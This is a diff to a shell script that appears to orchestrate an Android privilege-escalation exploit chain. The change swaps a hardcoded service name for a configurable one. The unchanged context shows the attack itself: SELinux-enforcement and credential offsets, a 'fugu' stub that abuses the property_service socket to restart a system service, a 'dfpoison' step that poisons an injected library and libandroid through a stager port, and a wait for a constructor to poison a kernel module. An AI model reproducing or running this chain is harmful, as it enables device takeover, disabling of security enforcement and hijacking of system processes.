@@ -181,7 +181,10 @@ for v in DSEL DFV DPT DSSUSE ENF_OFF CRED_OFF CRED_SEC_OFF \
     [ -n "$val" ] || die "missing $v from $JSON"
 done
 
-log "resolved: carrier=$CARRIER_PATH inject_lib=$INJECT_LIB shell_cfg=$SHELL_CFG merged=$MERGED"
+SVC_NAME=$(json_get "$JSON" services tracking)
+[ -n "$SVC_NAME" ] || SVC_NAME="trackingservice"
+
+log "resolved: carrier=$CARRIER_PATH inject_lib=$INJECT_LIB svc=$SVC_NAME shell_cfg=$SHELL_CFG merged=$MERGED"
 
 # ---------- preflight ----------
 ge_before=$(getenforce)
@@ -272,7 +275,7 @@ if [ "$MERGED" != "true" ]; then
 
     log "stage 1: libas.spec"
     "$DF/fugu" libas-stub \
-        /dev/socket/property_service ctl.restart trackingservice \
+        /dev/socket/property_service ctl.restart $SVC_NAME \
         "$DUMP_OFF" "$DUMP_SIZE" "$TMP/out_libas.spec" || die "libas-stub"
 
     log "stage 1: poison inject-lib + libandroid (native dfpoison, Stager SA :$PORT)"
@@ -282,20 +285,20 @@ if [ "$MERGED" != "true" ]; then
     echo "$out"
     case "$out" in *"wrote="*) : ;; *) die "dfpoison batch (stage 1)" ;; esac
 
-    log "stage 1: dumpsys input -> trackingservice restart"
-    PID0=$(pidof trackingservice)
+    log "stage 1: dumpsys input -> $SVC_NAME restart"
+    PID0=$(pidof $SVC_NAME)
     dumpsys input >/dev/null 2>&1
     PID1=$PID0
     i=0
     while [ "$i" -lt 180 ]; do
         sleep 0.1
-        PID1=$(pidof trackingservice)
+        PID1=$(pidof $SVC_NAME)
         [ -n "$PID1" ] && [ "$PID1" != "$PID0" ] && break
         i=$((i + 1))
     done
-    [ -z "$PID1" ]       && die "trackingservice died"
-    [ "$PID1" = "$PID0" ] && die "trackingservice did not restart"
-    log "trackingservice $PID0 -> $PID1"
+    [ -z "$PID1" ]       && die "$SVC_NAME died"
+    [ "$PID1" = "$PID0" ] && die "$SVC_NAME did not restart"
+    log "$SVC_NAME $PID0 -> $PID1"
     log "settling ${SETTLE}s for ctor to poison flip.ko + cfg"
     sleep "$SETTLE"
 
@@ -400,7 +403,7 @@ log "inject stub length = ${STUB_LEN}B"
 
 log "build libas.spec"
 "$DF/fugu" libas-stub \
-    /dev/socket/property_service ctl.restart trackingservice \
+    /dev/socket/property_service ctl.restart $SVC_NAME \
     "$DUMP_OFF" "$DUMP_SIZE" "$TMP/out_libas.spec" || die "libas-stub"
 
 log "poison inject-lib + libandroid (native dfpoison, Stager SA :$PORT)"
@@ -410,20 +413,20 @@ out=$("$TMP/dfpoison" "$PORT" "$SPI" "$KEYMAT" \
 echo "$out"
 case "$out" in *"wrote="*) : ;; *) die "dfpoison batch" ;; esac
 
-log "dumpsys input -> trackingservice restart"
-PID0=$(pidof trackingservice)
+log "dumpsys input -> $SVC_NAME restart"
+PID0=$(pidof $SVC_NAME)
 dumpsys input >/dev/null 2>&1
 PID1=$PID0
 i=0
 while [ "$i" -lt 180 ]; do
     sleep 0.1
-    PID1=$(pidof trackingservice)
+    PID1=$(pidof $SVC_NAME)
     [ -n "$PID1" ] && [ "$PID1" != "$PID0" ] && break
     i=$((i + 1))
 done
-[ -z "$PID1" ]       && die "trackingservice died"
-[ "$PID1" = "$PID0" ] && die "trackingservice did not restart"
-log "trackingservice $PID0 -> $PID1"
+[ -z "$PID1" ]       && die "$SVC_NAME died"
+[ "$PID1" = "$PID0" ] && die "$SVC_NAME did not restart"
+log "$SVC_NAME $PID0 -> $PID1"
 log "settling ${SETTLE}s for ctor to poison $CARRIER_KO"
 sleep "$SETTLE"
 
